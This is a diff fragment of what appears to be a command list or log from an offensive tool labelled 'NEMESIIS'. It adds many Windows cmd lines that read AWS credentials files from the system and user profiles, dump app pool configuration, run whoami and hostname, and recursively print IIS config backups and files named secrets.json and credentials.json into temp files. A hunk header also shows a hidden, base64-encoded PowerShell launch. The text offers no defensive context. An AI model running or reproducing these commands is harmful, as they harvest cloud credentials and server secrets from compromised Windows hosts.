 (type %APP_POOL_CONFIG%) > %TEMP%\ggi 2> %TEMP%\ggie & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\go1 2> %TEMP%\go1e & echo NEMESIIS-END>>%TEMP%\o
+(type %APP_POOL_CONFIG%) > %TEMP%\gq2 2> %TEMP%\gq2e & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\gzs 2> %TEMP%\gzse & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\i3c 2> %TEMP%\i3ce & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\i3g 2> %TEMP%\i3ge & echo NEMESIIS-END>>%TEMP%\o
@@ -1225,6 +1271,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %APP_POOL_CONFIG%) > %TEMP%\rw4 2> %TEMP%\rw4e & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\s3a 2> %TEMP%\s3ae & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\s7i 2> %TEMP%\s7ie & echo NEMESIIS-END>>%TEMP%\o
+(type %APP_POOL_CONFIG%) > %TEMP%\s90 2> %TEMP%\s90e & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\sd8 2> %TEMP%\sd8e & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\sx0 2> %TEMP%\sx0e & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\sys 2> %TEMP%\syse & echo NEMESIIS-END>>%TEMP%\o
@@ -1242,6 +1289,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %APP_POOL_CONFIG%) > %TEMP%\vh1 2> %TEMP%\vh1e & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\vsr 2> %TEMP%\vsre & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\vu1 2> %TEMP%\vu1e & echo NEMESIIS-END>>%TEMP%\o
+(type %APP_POOL_CONFIG%) > %TEMP%\vuz 2> %TEMP%\vuze & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\w0t 2> %TEMP%\w0te & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\w9v 2> %TEMP%\w9ve & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\wdb 2> %TEMP%\wdbe & echo NEMESIIS-END>>%TEMP%\o
@@ -1289,6 +1337,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\4ef 2> %TEMP%\4efe & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\4eu 2> %TEMP%\4eue & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\4fk 2> %TEMP%\4fke & echo NEMESIIS-END>>%TEMP%\o
+(type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\4ga 2> %TEMP%\4gae & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\4k8 2> %TEMP%\4k8e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\4kw 2> %TEMP%\4kwe & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\4ld 2> %TEMP%\4lde & echo NEMESIIS-END>>%TEMP%\o
@@ -1312,12 +1361,14 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\7wd 2> %TEMP%\7wde & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\84w 2> %TEMP%\84we & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\8b0 2> %TEMP%\8b0e & echo NEMESIIS-END>>%TEMP%\o
+(type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\8e9 2> %TEMP%\8e9e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\8eb 2> %TEMP%\8ebe & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\8hr 2> %TEMP%\8hre & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\8iq 2> %TEMP%\8iqe & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\8l3 2> %TEMP%\8l3e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\8rq 2> %TEMP%\8rqe & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\8ui 2> %TEMP%\8uie & echo NEMESIIS-END>>%TEMP%\o
+(type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\8x3 2> %TEMP%\8x3e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\93p 2> %TEMP%\93pe & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\9eo 2> %TEMP%\9eoe & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\9ev 2> %TEMP%\9eve & echo NEMESIIS-END>>%TEMP%\o
@@ -1334,6 +1385,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\c0u 2> %TEMP%\c0ue & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\cfx 2> %TEMP%\cfxe & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\cim 2> %TEMP%\cime & echo NEMESIIS-END>>%TEMP%\o
+(type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\co8 2> %TEMP%\co8e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\d0u 2> %TEMP%\d0ue & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\doh 2> %TEMP%\dohe & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\duy 2> %TEMP%\duye & echo NEMESIIS-END>>%TEMP%\o
@@ -1353,6 +1405,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\g78 2> %TEMP%\g78e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\ggi 2> %TEMP%\ggie & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\go1 2> %TEMP%\go1e & echo NEMESIIS-END>>%TEMP%\o
+(type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\gq2 2> %TEMP%\gq2e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\gzs 2> %TEMP%\gzse & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\i3c 2> %TEMP%\i3ce & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\i3g 2> %TEMP%\i3ge & echo NEMESIIS-END>>%TEMP%\o
@@ -1397,6 +1450,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\rw4 2> %TEMP%\rw4e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\s3a 2> %TEMP%\s3ae & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\s7i 2> %TEMP%\s7ie & echo NEMESIIS-END>>%TEMP%\o
+(type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\s90 2> %TEMP%\s90e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\sd8 2> %TEMP%\sd8e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\sh3 2> %TEMP%\sh3e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\sx0 2> %TEMP%\sx0e & echo NEMESIIS-END>>%TEMP%\o
@@ -1415,6 +1469,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\vh1 2> %TEMP%\vh1e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\vsr 2> %TEMP%\vsre & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\vu1 2> %TEMP%\vu1e & echo NEMESIIS-END>>%TEMP%\o
+(type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\vuz 2> %TEMP%\vuze & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\w0t 2> %TEMP%\w0te & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\w9v 2> %TEMP%\w9ve & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\wdb 2> %TEMP%\wdbe & echo NEMESIIS-END>>%TEMP%\o
@@ -1462,6 +1517,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\4ef 2> %TEMP%\4efe & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\4eu 2> %TEMP%\4eue & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\4fk 2> %TEMP%\4fke & echo NEMESIIS-END>>%TEMP%\o
+(type %USERPROFILE%\.aws\credentials) > %TEMP%\4ga 2> %TEMP%\4gae & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\4k8 2> %TEMP%\4k8e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\4kw 2> %TEMP%\4kwe & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\4ld 2> %TEMP%\4lde & echo NEMESIIS-END>>%TEMP%\o
@@ -1485,12 +1541,14 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\7wd 2> %TEMP%\7wde & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\84w 2> %TEMP%\84we & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\8b0 2> %TEMP%\8b0e & echo NEMESIIS-END>>%TEMP%\o
+(type %USERPROFILE%\.aws\credentials) > %TEMP%\8e9 2> %TEMP%\8e9e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\8eb 2> %TEMP%\8ebe & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\8hr 2> %TEMP%\8hre & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\8iq 2> %TEMP%\8iqe & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\8l3 2> %TEMP%\8l3e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\8rq 2> %TEMP%\8rqe & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\8ui 2> %TEMP%\8uie & echo NEMESIIS-END>>%TEMP%\o
+(type %USERPROFILE%\.aws\credentials) > %TEMP%\8x3 2> %TEMP%\8x3e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\93p 2> %TEMP%\93pe & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\9eo 2> %TEMP%\9eoe & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\9ev 2> %TEMP%\9eve & echo NEMESIIS-END>>%TEMP%\o
@@ -1507,6 +1565,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\c0u 2> %TEMP%\c0ue & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\cfx 2> %TEMP%\cfxe & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\cim 2> %TEMP%\cime & echo NEMESIIS-END>>%TEMP%\o
+(type %USERPROFILE%\.aws\credentials) > %TEMP%\co8 2> %TEMP%\co8e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\d0u 2> %TEMP%\d0ue & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\doh 2> %TEMP%\dohe & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\duy 2> %TEMP%\duye & echo NEMESIIS-END>>%TEMP%\o
@@ -1526,6 +1585,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\g78 2> %TEMP%\g78e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\ggi 2> %TEMP%\ggie & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\go1 2> %TEMP%\go1e & echo NEMESIIS-END>>%TEMP%\o
+(type %USERPROFILE%\.aws\credentials) > %TEMP%\gq2 2> %TEMP%\gq2e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\gzs 2> %TEMP%\gzse & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\i3c 2> %TEMP%\i3ce & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\i3g 2> %TEMP%\i3ge & echo NEMESIIS-END>>%TEMP%\o
@@ -1570,6 +1630,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\rw4 2> %TEMP%\rw4e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\s3a 2> %TEMP%\s3ae & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\s7i 2> %TEMP%\s7ie & echo NEMESIIS-END>>%TEMP%\o
+(type %USERPROFILE%\.aws\credentials) > %TEMP%\s90 2> %TEMP%\s90e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\sd8 2> %TEMP%\sd8e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\sh3 2> %TEMP%\sh3e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\sx0 2> %TEMP%\sx0e & echo NEMESIIS-END>>%TEMP%\o
@@ -1588,6 +1649,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\vh1 2> %TEMP%\vh1e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\vsr 2> %TEMP%\vsre & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\vu1 2> %TEMP%\vu1e & echo NEMESIIS-END>>%TEMP%\o
+(type %USERPROFILE%\.aws\credentials) > %TEMP%\vuz 2> %TEMP%\vuze & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\w0t 2> %TEMP%\w0te & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\w9v 2> %TEMP%\w9ve & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\wdb 2> %TEMP%\wdbe & echo NEMESIIS-END>>%TEMP%\o
@@ -1635,6 +1697,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (whoami & hostname) > %TEMP%\4ef 2> %TEMP%\4efe & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\4eu 2> %TEMP%\4eue & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\4fk 2> %TEMP%\4fke & echo NEMESIIS-END>>%TEMP%\o
+(whoami & hostname) > %TEMP%\4ga 2> %TEMP%\4gae & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\4k8 2> %TEMP%\4k8e & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\4kw 2> %TEMP%\4kwe & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\4ld 2> %TEMP%\4lde & echo NEMESIIS-END>>%TEMP%\o
@@ -1658,12 +1721,14 @@ powershell -NoProfile -Command echo NMSgjqza
 (whoami & hostname) > %TEMP%\7wd 2> %TEMP%\7wde & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\84w 2> %TEMP%\84we & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\8b0 2> %TEMP%\8b0e & echo NEMESIIS-END>>%TEMP%\o
+(whoami & hostname) > %TEMP%\8e9 2> %TEMP%\8e9e & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\8eb 2> %TEMP%\8ebe & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\8hr 2> %TEMP%\8hre & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\8iq 2> %TEMP%\8iqe & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\8l3 2> %TEMP%\8l3e & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\8rq 2> %TEMP%\8rqe & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\8ui 2> %TEMP%\8uie & echo NEMESIIS-END>>%TEMP%\o
+(whoami & hostname) > %TEMP%\8x3 2> %TEMP%\8x3e & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\93p 2> %TEMP%\93pe & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\9eo 2> %TEMP%\9eoe & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\9ev 2> %TEMP%\9eve & echo NEMESIIS-END>>%TEMP%\o
@@ -1680,6 +1745,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (whoami & hostname) > %TEMP%\c0u 2> %TEMP%\c0ue & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\cfx 2> %TEMP%\cfxe & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\cim 2> %TEMP%\cime & echo NEMESIIS-END>>%TEMP%\o
+(whoami & hostname) > %TEMP%\co8 2> %TEMP%\co8e & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\d0u 2> %TEMP%\d0ue & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\doh 2> %TEMP%\dohe & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\duy 2> %TEMP%\duye & echo NEMESIIS-END>>%TEMP%\o
@@ -1699,6 +1765,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (whoami & hostname) > %TEMP%\g78 2> %TEMP%\g78e & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\ggi 2> %TEMP%\ggie & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\go1 2> %TEMP%\go1e & echo NEMESIIS-END>>%TEMP%\o
+(whoami & hostname) > %TEMP%\gq2 2> %TEMP%\gq2e & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\gzs 2> %TEMP%\gzse & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\i3c 2> %TEMP%\i3ce & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\i3g 2> %TEMP%\i3ge & echo NEMESIIS-END>>%TEMP%\o
@@ -1743,6 +1810,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (whoami & hostname) > %TEMP%\rw4 2> %TEMP%\rw4e & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\s3a 2> %TEMP%\s3ae & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\s7i 2> %TEMP%\s7ie & echo NEMESIIS-END>>%TEMP%\o
+(whoami & hostname) > %TEMP%\s90 2> %TEMP%\s90e & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\sd8 2> %TEMP%\sd8e & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\sh3 2> %TEMP%\sh3e & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\sx0 2> %TEMP%\sx0e & echo NEMESIIS-END>>%TEMP%\o
@@ -1761,6 +1829,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (whoami & hostname) > %TEMP%\vh1 2> %TEMP%\vh1e & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\vsr 2> %TEMP%\vsre & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\vu1 2> %TEMP%\vu1e & echo NEMESIIS-END>>%TEMP%\o
+(whoami & hostname) > %TEMP%\vuz 2> %TEMP%\vuze & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\w0t 2> %TEMP%\w0te & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\w9v 2> %TEMP%\w9ve & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\wdb 2> %TEMP%\wdbe & echo NEMESIIS-END>>%TEMP%\o
@@ -1821,6 +1890,7 @@ powershell -nop -w hidden -enc dAByAHkAewBbAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8Aa
 (echo Qr6dfZNB) > %TEMP%\o 2> %TEMP%\e & echo GWYGDVQD>>%TEMP%\o
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\2gc 2> %TEMP%\2gce & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\8ui 2> %TEMP%\8uie & echo NEMESIIS-END>>%TEMP%\o
+(for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\8x3 2> %TEMP%\8x3e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\i3g 2> %TEMP%\i3ge & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\ia9 2> %TEMP%\ia9e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\n2s 2> %TEMP%\n2se & echo NEMESIIS-END>>%TEMP%\o
